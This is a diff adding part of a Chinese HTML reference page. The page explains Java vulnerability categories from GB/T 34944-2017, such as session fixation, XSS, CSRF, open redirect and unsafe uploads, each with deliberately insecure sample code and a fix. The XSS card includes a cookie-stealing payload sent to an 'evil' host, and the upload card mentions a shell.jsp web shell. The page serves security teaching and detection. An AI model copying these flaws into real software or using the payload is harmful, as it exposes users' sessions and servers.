+    <pre class="code-block"><code>@GetMapping(&quot;/login&quot;)
+public void login(HttpServletResponse resp, String sid) {
+    Cookie c = new Cookie(&quot;JSESSIONID&quot;, sid);
+    c.setSecure(false);       // HTTPS 会话中未设 Secure
+    resp.addCookie(c);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">JSESSIONID → Cookie 未设 Secure/HttpOnly → 可经 http 明文发送</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">会话 ID 可通过明文连接泄露，或被 XSS 脚本读取。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">HTTPS 会话中的敏感 Cookie 未设置 Secure（及 HttpOnly）属性。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">已设置 Secure/HttpOnly，且不会通过 http 发送，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">c.setSecure(true); c.setHttpOnly(true); 并配置 HSTS。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">32</span>
+    <span class="card-title-wrap">
+      <span class="card-title">未使用盐值计算散列值</span>
+      <span class="card-meta">6.2.6.18 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public String hash(String password) {
+    return DigestUtils.md5Hex(password);   // 无盐，相同口令散列相同
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">password → MD5(无盐) → 固定散列值</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">彩虹表可批量反查；相同口令用户散列值相同，泄露一份即全暴露。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">口令散列不加盐，或所有用户共用同一固定盐。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">每条记录使用独立随机盐再散列，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">使用 bcrypt/Argon2/PBKDF2（内部自动生成随机盐）。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="安全功能">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">33</span>
+    <span class="card-title-wrap">
+      <span class="card-title">RSA算法未使用最优非对称加密填充</span>
+      <span class="card-meta">6.2.6.19 · 安全功能</span>
+    </span>
+    <span class="card-cat">安全功能</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public byte[] encrypt(byte[] data, PublicKey key) throws Exception {
+    Cipher c = Cipher.getInstance(&quot;RSA&quot;);   // 默认 PKCS#1 v1.5，非 OAEP
+    c.init(Cipher.ENCRYPT_MODE, key);
+    return c.doFinal(data);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">data → RSA/PKCS#1 v1.5 → 密文（非最优填充）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">PKCS#1 v1.5 存在 Bleichenbacher 填充预言攻击风险。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">RSA 使用 NoPadding 或 PKCS#1 v1.5，而非 OAEP 最优非对称加密填充。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">使用 OAEP（如 RSA/ECB/OAEPWithSHA-256AndMGF1Padding），则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">改用 OAEP 填充并配合签名（RSA-SHA256）。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="处理程序错误">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">34</span>
+    <span class="card-title-wrap">
+      <span class="card-title">未限制危险类型文件的上传</span>
+      <span class="card-meta">6.2.4.1 · 处理程序错误</span>
+    </span>
+    <span class="card-cat">处理程序错误</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/upload&quot;)
+public String upload(@RequestParam MultipartFile file) throws IOException {
+    File dest = new File(&quot;/var/www/html/upload/&quot; + file.getOriginalFilename());
+    file.transferTo(dest);     // 无类型校验，可直接上传 jsp/jar
+    return &quot;ok&quot;;
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">file.getOriginalFilename() → 拼接 Web 目录 → transferTo（危险文件落地）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">上传 shell.jsp 后访问 URL 即可执行，获取服务器控制权。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">上传未校验扩展名/MIME/文件内容，危险脚本可落地到 Web 目录。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">白名单校验类型、服务端重命名并存到非 Web 目录，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">白名单扩展名+MIME+魔数校验；随机重命名；存到静态域名/对象存储。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="不充分的封装">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">35</span>
+    <span class="card-title-wrap">
+      <span class="card-title">可序列化的类包含敏感数据</span>
+      <span class="card-meta">6.2.5.1 · 不充分的封装</span>
+    </span>
+    <span class="card-cat">不充分的封装</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public class User implements Serializable {
+    private String username;
+    private String password;    // 敏感字段参与序列化
+    private String secretKey;   // 密钥也可被序列化写出
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">User 对象 → ObjectOutputStream.writeObject → 含口令/密钥的字节流</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">序列化数据被截获或反序列化即可读到敏感字段。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">实现 Serializable 的类含口令/密钥等敏感字段且未做序列化控制。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">敏感字段标记 transient 或不参与序列化/已加密，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">敏感字段 transient；自定义 writeObject；改用受控的 DTO 序列化。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="不充分的封装">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">36</span>
+    <span class="card-title-wrap">
+      <span class="card-title">违反信任边界</span>
+      <span class="card-meta">6.2.5.2 · 不充分的封装</span>
+    </span>
+    <span class="card-cat">不充分的封装</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>public void updateProfile(HttpServletRequest req, User user) {
+    user.setRole(req.getParameter(&quot;role&quot;));          // 外部数据直接进实体
+    user.setApproved(Boolean.parseBoolean(req.getParameter(&quot;approved&quot;)));
+    dao.save(user);                                   // 写入数据库
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">req.getParameter(role/approved) → 直接赋给业务实体 → 持久化</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者传 role=admin、approved=true 自行提权或绕过审批。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">数据从不可信边界流入可信域却未经验证，程序错误信任未验证数据。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">跨信任边界前已做身份验证/校验/清洗，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">用独立请求 DTO 接收；角色/审批状态由服务端根据权限和流程赋值。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="时间和状态">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">37</span>
+    <span class="card-title-wrap">
+      <span class="card-title">会话固定</span>
+      <span class="card-meta">6.2.7.1 · 时间和状态</span>
+    </span>
+    <span class="card-cat">时间和状态</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/login&quot;)
+public String login(HttpSession session, String user, String pwd) {
+    if (auth(user, pwd)) {
+        session.setAttribute(&quot;user&quot;, user);   // 登录前后 Session ID 未变
+        return &quot;ok&quot;;
+    }
+    return &quot;fail&quot;;
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">攻击者预设的 JSESSIONID → 用户登录后该 ID 仍有效 → 会话被劫持</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者在登录前设置受害者 Session ID，即可共享登录后的会话。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">认证前后 Session ID 未更换，攻击者可预设 ID 诱导用户使用。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">认证成功后重新生成 Session ID，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">登录成功后调用 request.changeSessionId() 或重建 Session。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="时间和状态">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">38</span>
+    <span class="card-title-wrap">
+      <span class="card-title">会话永不过期</span>
+      <span class="card-meta">6.2.7.2 · 时间和状态</span>
+    </span>
+    <span class="card-cat">时间和状态</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/extend&quot;)
+public void extend(HttpSession session) {
+    session.setMaxInactiveInterval(-1);   // -1 表示永不过期
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">setMaxInactiveInterval(-1) → 会话永不过期（sink）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">口令泄露或会话被窃后，攻击者可无限期使用它。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">会话无超时设置或超时设为无限，缺少绝对有效期。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">设置了合理的最大非活动间隔及绝对超时，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">设置合理超时（如 30 分钟）；退出登录时 invalidate；支持强制下线。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="Web问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">39</span>
+    <span class="card-title-wrap">
+      <span class="card-title">跨站脚本（XSS）</span>
+      <span class="card-meta">6.2.8.1 · Web问题</span>
+    </span>
+    <span class="card-cat">Web问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/search&quot;)
+@ResponseBody
+public String search(@RequestParam String q) {
+    return &quot;&lt;h1&gt;搜索结果：&quot; + q + &quot;&lt;/h1&gt;&quot;;   // 未转义直接拼进 HTML
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">q(request) → 字符串拼接 HTML → 响应体（浏览器执行）</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">q=\document.location=&#x27;http://evil?c=&#x27;+document.cookie\ 窃取 Cookie。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用户输入未经上下文相关编码直接输出到 HTML/JS/属性中。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">输出已做对应上下文的转义，或使用模板引擎自动转义，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">用 HtmlUtils.htmlEscape 或模板自动转义；设置 CSP。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="Web问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">40</span>
+    <span class="card-title-wrap">
+      <span class="card-title">跨站请求伪造（CSRF）</span>
+      <span class="card-meta">6.2.8.2 · Web问题</span>
+    </span>
+    <span class="card-cat">Web问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/transfer&quot;)
+public void transfer(@RequestParam String to, @RequestParam double amt) {
+    accountService.debit(currentUser(), amt);   // 无 CSRF Token 校验
+    accountService.credit(to, amt);
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">用户已登录（浏览器自动带 Cookie）→ 恶意站点表单 POST → 执行转账</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">用户访问恶意页面即被静默转账/改资料，用户毫不知情。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">状态变更请求无 Token/二次校验，浏览器会自动携带身份凭证。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">有不可预测的 CSRF Token 或 SameSite Cookie 等防护，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">Spring Security CSRF 防护；关键操作二次确认；Cookie 设 SameSite=Lax。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="Web问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">41</span>
+    <span class="card-title-wrap">
+      <span class="card-title">HTTP响应拆分</span>
+      <span class="card-meta">6.2.8.3 · Web问题</span>
+    </span>
+    <span class="card-cat">Web问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/go&quot;)
+public void go(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+    resp.sendRedirect(req.getParameter(&quot;url&quot;));    // url 含 CRLF 可拆分响应
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">url(request) 含 %0d%0a → sendRedirect 写入响应头 → 拆出伪造响应</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">攻击者注入 Set-Cookie 或伪造响应体，实施会话固定/缓存投毒。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">外部输入含 CR/LF 被写入 HTTP 响应头，可拆分出多个响应。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">对写入响应头的输入做 CRLF 过滤/编码，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">拒绝含 \\r \\n 的输入；使用框架提供的安全响应头 API。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="Web问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">42</span>
+    <span class="card-title-wrap">
+      <span class="card-title">开放重定向</span>
+      <span class="card-meta">6.2.8.4 · Web问题</span>
+    </span>
+    <span class="card-cat">Web问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/go&quot;)
+public void go(@RequestParam String next, HttpServletResponse resp) throws IOException {
+    resp.sendRedirect(next);    // 跳转目标完全由用户决定
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">next(request) → sendRedirect → 浏览器跳到任意外部站点</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">构造 next=http://phishing.com 实施钓鱼，借可信域名骗取用户。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">重定向目标由用户输入决定，可跳转到外部恶意站点。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">目标限制在白名单 URL 或相对路径，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">只接受相对路径或白名单域名；对 next 做前缀校验。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="Web问题">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">43</span>
+    <span class="card-title-wrap">
+      <span class="card-title">依赖外部提供的文件的名称或扩展名</span>
+      <span class="card-meta">6.2.8.5 · Web问题</span>
+    </span>
+    <span class="card-cat">Web问题</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@PostMapping(&quot;/avatar&quot;)
+public void avatar(@RequestParam MultipartFile file) throws IOException {
+    String ext = file.getOriginalFilename().split(&quot;\\.&quot;)[1]; // 外部名决定扩展名
+    Files.copy(file.getInputStream(), Paths.get(&quot;/data/avatar.&quot; + ext));
+}</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">getOriginalFilename → 拆分扩展名 → 拼接存储路径</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">伪造 ext=jsp 或超长文件名，写出意外路径或危险类型文件。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">用外部提供的文件名/扩展名决定存储路径或后续处理逻辑。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">服务端重命名+白名单扩展名校验，不依赖外部名称，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">UUID 重命名；用魔数/MIME 检测真实类型；扩展名从白名单映射。</div></div></div>
+  </div>
+</article>
+<article class="vuln-card reveal" data-category="用户界面错误">
+  <button class="card-head" type="button" aria-expanded="true">
+    <span class="card-num">44</span>
+    <span class="card-title-wrap">
+      <span class="card-title">点击劫持</span>
+      <span class="card-meta">6.2.9.1 · 用户界面错误</span>
+    </span>
+    <span class="card-cat">用户界面错误</span>
+    <span class="card-toggle" aria-hidden="true">−</span>
+  </button>
+  <div class="card-body">
+    <div class="code-label">实例源码</div>
+    <pre class="code-block"><code>@GetMapping(&quot;/account&quot;)
+public String account() { return &quot;account&quot;; }
+// 响应未设置 X-Frame-Options / CSP frame-ancestors
+// 攻击者页面：&lt;iframe src=&quot;目标站/account&quot; style=&quot;opacity:0&quot;&gt; 覆盖诱导点击</code></pre>
+    <div class="facts"><div class="fact"><div class="fact-label">数据流 / 成因</div><div class="fact-body">目标页面可被任意站点 iframe 嵌套 + 透明覆盖 → 用户误点敏感操作</div></div>
+<div class="fact"><div class="fact-label">危害</div><div class="fact-body">用户在不知情下修改资料、转账或授权，造成实际损失。</div></div>
+<div class="fact"><div class="fact-label">判定要点</div><div class="fact-body">页面可被恶意站点用 iframe 嵌套且无防护响应头。</div></div>
+<div class="fact"><div class="fact-label">误报边界</div><div class="fact-body">设置了 X-Frame-Options 或 CSP frame-ancestors，则不报。</div></div>
+<div class="fact"><div class="fact-label">修复示例</div><div class="fact-body">添加 X-Frame-Options: DENY/SAMEORIGIN 或 CSP frame-ancestors &#x27;self&#x27;。</div></div></div>
+  </div>
+</article></div>
+    <div class="empty" id="empty">没有匹配的漏洞类别，试试其他关键词。</div>
+  </div>
+</div>
+
+<footer>
+  <span>GB/T 34944-2017 · Java 源代码漏洞 44 类 · 实例源码解读</span>
+  <span>编号来源：苏州华克斯解析图表；6.2.4.1 / 6.2.5.1 / 6.2.5.2 依 CN-SEC 解读补全</span>
+</footer>
+</div>
+<button class="to-top" id="toTop" type="button" aria-label="返回顶部">↑</button>
+<script>
+(function () {
+  var cards = Array.prototype.slice.call(document.querySelectorAll('.vuln-card'));
+  var chips = Array.prototype.slice.call(document.querySelectorAll('.chip'));
+  var sides = Array.prototype.slice.call(document.querySelectorAll('.side-item'));
+  var search = document.getElementById('search');
+  var count = document.getElementById('resultCount');
+  var empty = document.getElementById('empty');
+
+  // Code line numbers — textContent only, no HTML injection.
+  document.querySelectorAll('.code-block code').forEach(function (code) {
+    var lines = code.textContent.split('\n');
+    if (lines.length && lines[lines.length - 1] === '') lines.pop();
+    code.textContent = '';
+    lines.forEach(function (line, i) {
+      var span = document.createElement('span');
+      span.className = 'code-line';
+      span.setAttribute('data-line', String(i + 1));
+      span.textContent = line;
+      code.appendChild(span);
+    });
+  });
+
+  function applyFilter() {
+    var q = (search.value || '').trim().toLowerCase();
+    var cat = (document.querySelector('.chip.is-active') || {}).dataset?.cat || 'all';
+    var shown = 0;
+    cards.forEach(function (card) {
+      var hitCat = cat === 'all' || card.dataset.category === cat;
+      var hitText = !q || card.textContent.toLowerCase().indexOf(q) !== -1;
+      var show = hitCat && hitText;
+      card.classList.toggle('hidden', !show);
+      if (show) shown++;
+    });
+    count.textContent = '显示 ' + shown + ' / 44';
+    empty.style.display = shown ? 'none' : 'block';
+  }
+
+  function setCategory(cat) {
+    chips.forEach(function (c) { c.classList.toggle('is-active', c.dataset.cat === cat); });
+    sides.forEach(function (c) { c.classList.toggle('is-active', c.dataset.cat === cat); });
+    applyFilter();
+    if (window.innerWidth <= 900 && cat !== 'all') {
+      var first = cards.find(function (c) { return !c.classList.contains('hidden'); });
+      if (first) first.scrollIntoView({ behavior: 'smooth', block: 'start' });
+    }
+  }
+
+  chips.concat(sides).forEach(function (btn) {
+    btn.addEventListener('click', function () { setCategory(btn.dataset.cat); });
+  });
+  search.addEventListener('input', applyFilter);
+
+  document.querySelectorAll('.card-head').forEach(function (head) {
+    head.addEventListener('click', function () {
+      var card = head.closest('.vuln-card');
+      var collapsed = card.classList.toggle('collapsed');
+      head.setAttribute('aria-expanded', String(!collapsed));
+    });
+  });
+
+  var io = new IntersectionObserver(function (entries) {
+    entries.forEach(function (e) {
+      if (e.isIntersecting) { e.target.classList.add('in'); io.unobserve(e.target); }
+    });
+  }, { threshold: .08, rootMargin: '0px 0px -40px 0px' });
+  document.querySelectorAll('.reveal').forEach(function (el, i) {
+    el.style.transitionDelay = Math.min(i % 6 * 50, 250) + 'ms';
+    io.observe(el);
+  });
+
+  function countUp(el) {
+    var target = parseInt(el.getAttribute('data-count'), 10);
+    var start = performance.now();
+    function step(now) {
+      var p = Math.min((now - start) / 900, 1);
+      var v = Math.round(target * (1 - Math.pow(1 - p, 3)));
+      var suffix = el.querySelector('span');
+      el.textContent = String(v);
+      if (suffix) el.appendChild(suffix);
+      if (p < 1) requestAnimationFrame(step);
+    }
+    requestAnimationFrame(step);
+  }
+  var statIO = new IntersectionObserver(function (entries) {
+    entries.forEach(function (e) {
+      if (e.isIntersecting) { countUp(e.target); statIO.unobserve(e.target); }
+    });
+  }, { threshold: .5 });
+  document.querySelectorAll('.stat-num').forEach(function (el) { statIO.observe(el); });
+
+  var toTop = document.getElementById('toTop');
+  toTop.addEventListener('click', function () { window.scrollTo({ top: 0, behavior: 'smooth' }); });
+  window.addEventListener('scroll', function () { toTop.classList.toggle('show', window.scrollY > 600); }, { passive: true });
+})();
+</script>
+</body>
+</html>
